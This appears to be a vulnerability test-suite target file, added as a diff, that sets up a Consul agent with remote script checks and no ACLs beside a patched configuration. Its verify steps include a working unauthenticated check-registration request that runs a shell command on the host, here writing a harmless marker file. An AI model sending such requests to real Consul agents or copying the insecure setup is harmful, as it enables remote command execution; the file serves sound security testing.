@@ -1,0 +1,128 @@
+apiVersion: vulnsuite/v1
+kind: Target
+
+metadata:
+  id: consul-script-checks-rce
+  summary: >-
+    A HashiCorp Consul agent started with -enable-script-checks, its HTTP API
+    reachable on port 8500 and no ACLs, so any network client can register a
+    health check over the API whose command the agent then runs on its host
+    (CWE-306). The patched state starts the same agent with
+    -enable-local-script-checks instead, which refuses script checks
+    registered over the API. Verified benignly by registering a check that
+    writes one marker file, which the probe removes together with the check.
+  vuln_refs: [VS-MISCONF-CONSUL-SCRIPT-CHECKS-RCE]
+  cwe: [CWE-306]
+  severity: critical
+  class: [misconfig]
+  tags: [hashicorp, consul, unauth, rce, script-checks, misconfiguration, config-axis]
+  references:
+    - https://www.hashicorp.com/blog/protecting-consul-from-rce-risk-in-specific-configurations
+    - https://developer.hashicorp.com/consul/commands/agent
+    - https://developer.hashicorp.com/consul/api-docs/agent/check
+    - https://developer.hashicorp.com/consul/docs/secure/acl
+    - https://cwe.mitre.org/data/definitions/306.html
+  maintainer: ruzfi
+  added: "2026-12-25"
+  fidelity: real
+  detection: custom-only
+  verified_on:
+    date: "2026-12-25"
+    vulnsuite: v0.9.4
+    host: linux/arm64
+    states: [vulnerable, patched]
+
+base:
+  kind: image
+  image: hashicorp/consul:1.16.4
+  digest: sha256:f16ce06f0ec91dc1104668641a5a521db5e29ef40c44fd295a80d76974588d64
+
+service:
+  ports:
+    - { container: 8500, protocol: http }
+  healthcheck:
+    http: { path: /v1/status/leader, status: 200 }
+    timeout: 60s
+
+states:
+  vulnerable:
+    command: ["agent", "-server", "-bootstrap-expect=1", "-bind=127.0.0.1", "-client=0.0.0.0", "-enable-script-checks"]
+    overlay:
+      - { src: files/common/vs-consul-probe, dest: /usr/local/bin/vs-consul-probe, mode: "0755" }
+    seed:
+      - run: |
+          n=0
+          until curl -s -m 2 http://127.0.0.1:8500/v1/status/leader | grep -q ':8300'; do
+            n=$((n + 1)); [ "$n" -lt 40 ] || exit 1; sleep 1
+          done
+    verify:
+      - http:
+          method: GET
+          path: /v1/status/leader
+          status: 200
+          body_matches: '^"127\.0\.0\.1:8300"$'
+      - http:
+          method: GET
+          path: /v1/agent/self
+          status: 200
+          body_matches: '"Version":"1\.16\.4"[\s\S]*"EnableRemoteScriptChecks":true'
+      - http:
+          method: PUT
+          path: /v1/agent/check/register
+          headers: { Content-Type: application/json }
+          body: '{"ID":"vs-ttl","Name":"vs-ttl","TTL":"60s"}'
+          status: 200
+          header_matches: { X-Consul-Default-Acl-Policy: "^allow$" }
+      - http:
+          method: PUT
+          path: /v1/agent/check/register
+          headers: { Content-Type: application/json }
+          body: '{"ID":"vs-script","Name":"vs-script","Args":["sh","-c","echo vs-consul-$((7*191)) by $(id -un) > /tmp/vs-consul-marker"],"Interval":"1s","Timeout":"5s"}'
+          status: 200
+          header_matches: { X-Consul-Default-Acl-Policy: "^allow$" }
+          body_absent: "Scripts are disabled"
+      - exec:
+          run: /usr/local/bin/vs-consul-probe
+          expect_exit: 0
+          timeout: 60
+          stdout_matches: '^target: non-loopback yes\ncheck vs-script: script\ncheck vs-ttl: ttl\nmarker: vs-consul-1337 by consul\nderegister vs-script: 200\nderegister vs-ttl: 200\ncleanup: no marker\nchecks left: 0\n$'
+  patched:
+    command: ["agent", "-server", "-bootstrap-expect=1", "-bind=127.0.0.1", "-client=0.0.0.0", "-enable-local-script-checks"]
+    overlay:
+      - { src: files/common/vs-consul-probe, dest: /usr/local/bin/vs-consul-probe, mode: "0755" }
+    seed:
+      - run: |
+          n=0
+          until curl -s -m 2 http://127.0.0.1:8500/v1/status/leader | grep -q ':8300'; do
+            n=$((n + 1)); [ "$n" -lt 40 ] || exit 1; sleep 1
+          done
+    verify:
+      - http:
+          method: GET
+          path: /v1/status/leader
+          status: 200
+          body_matches: '^"127\.0\.0\.1:8300"$'
+      - http:
+          method: GET
+          path: /v1/agent/self
+          status: 200
+          body_matches: '"Version":"1\.16\.4"[\s\S]*"EnableLocalScriptChecks":true[\s\S]*"EnableRemoteScriptChecks":false'
+      - http:
+          method: PUT
+          path: /v1/agent/check/register
+          headers: { Content-Type: application/json }
+          body: '{"ID":"vs-ttl","Name":"vs-ttl","TTL":"60s"}'
+          status: 200
+          header_matches: { X-Consul-Default-Acl-Policy: "^allow$" }
+      - http:
+          method: PUT
+          path: /v1/agent/check/register
+          headers: { Content-Type: application/json }
+          body: '{"ID":"vs-script","Name":"vs-script","Args":["sh","-c","echo vs-consul-$((7*191)) by $(id -un) > /tmp/vs-consul-marker"],"Interval":"1s","Timeout":"5s"}'
+          status: 500
+          body_matches: "^Scripts are disabled on this agent from remote calls; to enable, configure 'enable_script_checks' to true"
+      - exec:
+          run: /usr/local/bin/vs-consul-probe
+          expect_exit: 0
+          timeout: 60
+          stdout_matches: '^target: non-loopback yes\ncheck vs-script: not registered\ncheck vs-ttl: ttl\nmarker: absent\nderegister vs-script: 404\nderegister vs-ttl: 200\ncleanup: no marker\nchecks left: 0\n$'
